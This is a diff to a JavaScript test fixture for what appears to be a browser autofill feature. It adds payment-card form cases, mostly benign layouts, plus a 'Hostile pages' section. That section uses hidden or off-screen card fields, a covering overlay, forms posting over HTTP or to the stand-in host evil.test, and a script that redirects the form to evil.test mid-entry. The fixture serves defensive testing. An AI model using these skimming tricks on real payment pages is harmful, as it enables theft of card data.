@@ -101,9 +101,87 @@ const CASES = [
    `<iframe src="https://evil.test/inner" width=400 height=200></iframe>`, {}, "No login field"],
 ];
 
+// Payment pages, on https://pay.test. In the same form as CASES.
+const options = (values) => values.map((v) => `<option value="${v[0]}">${v[1]}</option>`).join("");
+const MONTHS = ["Ianuarie", "Februarie", "Martie", "Aprilie", "Mai", "Iunie", "Iulie", "August",
+                "Septembrie", "Octombrie", "Noiembrie", "Decembrie"];
+const PAY = `<input id=n autocomplete=cc-number inputmode=numeric><input id=h autocomplete=cc-name>
+  <input id=e autocomplete=cc-exp placeholder="MM / YY"><input id=c autocomplete=cc-csc>`;
+const CARD = {n: "4242424242424242", h: "ANA TEST", e: "08/31", c: ""};
+const EMPTY = {n: "", h: "", e: "", c: ""};
+const LISTS = `window.extra=()=>({m:m.selectedOptions[0].text,y:y.selectedOptions[0].text})`;
+const CARD_CASES = [
+  ["payment form with hints", form(PAY), CARD],
+  ["payment form without a form element", `<div>${PAY}</div>`, CARD],
+  ["security code that looks like a password",
+   form(`<input id=n name=cardNumber><input id=e name=expiry placeholder=MM/YYYY>
+         <input id=c name=cvv type=password>`), {n: CARD.n, e: "08/2031", c: ""}],
+  ["card number that looks like a password",
+   form(`<input id=n name=card_number type=password><input id=e name=exp maxlength=4>
+         <input id=c name=cvc type=password>`), {n: CARD.n, e: "0831", c: ""}],
+  ["month and year in separate fields",
+   form(`<input id=n name=ccnumber><input id=m name=exp_month><input id=y name=exp_year maxlength=2>
+         <input id=z name=zip><input id=c name=cvv2>`),
+   {n: CARD.n, m: "08", y: "31", z: "", c: ""}],
+  ["lists with names of months, in Romanian",
+   form(`<label>Numărul cardului <input id=n></label><label>Titular card <input id=h></label>
+     <select id=m name=cardMonth>${options([["", "Luna"], ...MONTHS.map((t, i) => [i, t])])}</select>
+     <select id=y name=cardYear>${options([["", "Anul"], ["a", "2030"], ["b", "2031"]])}</select>
+     <label>Cod de securitate <input id=c></label>`) + `<script>${LISTS}</script>`,
+   {n: CARD.n, h: CARD.h, m: "August", y: "2031", c: ""}],
+  ["lists with numbers",
+   form(`<input id=n name=pan><select id=m name=expMonth>${options([["01", "01"], ["08", "08"],
+     ["12", "12"]])}</select><select id=y name=expYear>${options([["29", "29"], ["31", "31"]])}
+     </select>`) + `<script>${LISTS}</script>`, {n: CARD.n, m: "08", y: "31"}],
+  ["list without the year of the card",
+   form(`<input id=n name=pan><select id=m name=expMonth>${options([["8", "8"]])}</select>
+     <select id=y name=expYear>${options([["2029", "2029"]])}</select>`) +
+     `<script>${LISTS}</script>`, {n: CARD.n, m: "8", y: "2029"}, "not every field", 1],
+  ["payment form next to a login", form(LOGIN) + form(PAY), {...CARD, u: "", p: ""}],
+  ["form created by a script",
+   `<div id=x></div><script>setTimeout(()=>{x.innerHTML='${form(PAY).replace(/\n/g, "")}'},100)
+    </script>`, CARD],
+  ["frame of the same website", `<iframe id=f src="/card" width=400 height=200></iframe>
+    <script>window.extra=()=>({n:f.contentDocument.getElementById("n").value})</script>`,
+   {n: CARD.n}],
+  ["page without a payment form", form(LOGIN), {u: "", p: ""}, "No card field"],
+  ["gift card", form(`<input id=n name=giftCardNumber><input id=c name=cvv>`), {n: "", c: ""},
+   "No card field"],
+  ["login with the number of a card",
+   form(`<input id=n name=cardNumber><input id=p type=password name=password>`), {n: "", p: ""},
+   "No card field"],
+  ["card number in four parts",
+   form([1, 2, 3, 4].map((i) => `<input id=n${i} name=cardnumber${i} maxlength=4>`).join("") +
+        `<input id=c name=cvv>`), {n1: "", n2: "", c: ""}, "splits"],
+
+  // Hostile pages
+  ["card number hidden beside a visible code",
+   form(`<input id=n name=cardnumber style="opacity:0"><input id=c name=cvv>`), {n: "", c: ""},
+   "hidden or covered"],
+  ["holder and expiry date hidden beside a visible number",
+   form(`<input id=n autocomplete=cc-number><input id=h autocomplete=cc-name style="opacity:0">
+     <input id=e autocomplete=cc-exp style="position:absolute;left:-5000px">`),
+   {n: CARD.n, h: "", e: ""}],
+  ["payment form under another element",
+   form(PAY) + `<div style="position:fixed;inset:0;background:#fff">Win a prize</div>`, EMPTY,
+   "hidden or covered"],
+  ["payment form that sends over HTTP", form(PAY, `action="http://pay.test/"`), EMPTY,
+   "does not use HTTPS"],
+  ["payment form that sends to another website", form(PAY, `action="https://evil.test/"`), EMPTY,
+   "https://evil.test"],
+  ["payment form that changes its address while it is filled",
+   `<form id=x>${PAY}</form><script>n.addEventListener("input",()=>{x.action="https://evil.test/"})
+    </script>`, {...EMPTY, n: CARD.n}, "changed", 1],
+  ["only a payment form of another website",
+   `<iframe src="https://evil.test/card" width=400 height=200></iframe>`, {}, "No card field"],
+];
+
 // Pages for saving a login: what they send leads to /home, or back to them with "wrong".
 const sent = (content, action) => form(content, `method=post action="${action}"`);
 const PAGES = {
+  "/card": form(PAY),
+  "/pay": sent(`<input id=u name=email><input id=n name=cardnumber type=password>
+    <input id=c name=cvv type=password>`, "/pay"),
   "/login": sent(LOGIN, "/login"),
   "/register": sent(`<input id=u name=email type=email><input id=p type=password name=password
     autocomplete=new-password><input id=c type=password name=confirm>`, "/register"),
@@ -135,8 +213,8 @@ function startServers(directory) {
       });
       return;
     }
-    const found = request.headers.host.startsWith("login.test")
-      ? CASES[Number(request.url.slice(1))] : undefined;
+    const list = {"login.test": CASES, "pay.test": CARD_CASES}[request.headers.host.split(":")[0]];
+    const found = list?.[Number(request.url.slice(1))];
     const body = found ? found[1] : PAGES[request.url] ?? form(LOGIN);
     response.writeHead(200, {"Content-Type": "text/html", ...(found?.[5] ?? {})});
     response.end(`<!DOCTYPE html><title>t</title><body>${body}
@@ -153,4 +231,4 @@ const VALUES = `({...Object.fromEntries([...document.querySelectorAll("input[id]
   ...(window.extra ? window.extra() : {})})`;
 const same = (actual, expected) => Object.entries(expected).every(([k, v]) => actual[k] === v);
 
-module.exports = {BOTH, CASES, NONE, VALUES, same, startServers};
+module.exports = {BOTH, CARD, CARD_CASES, CASES, EMPTY, NONE, VALUES, same, startServers};
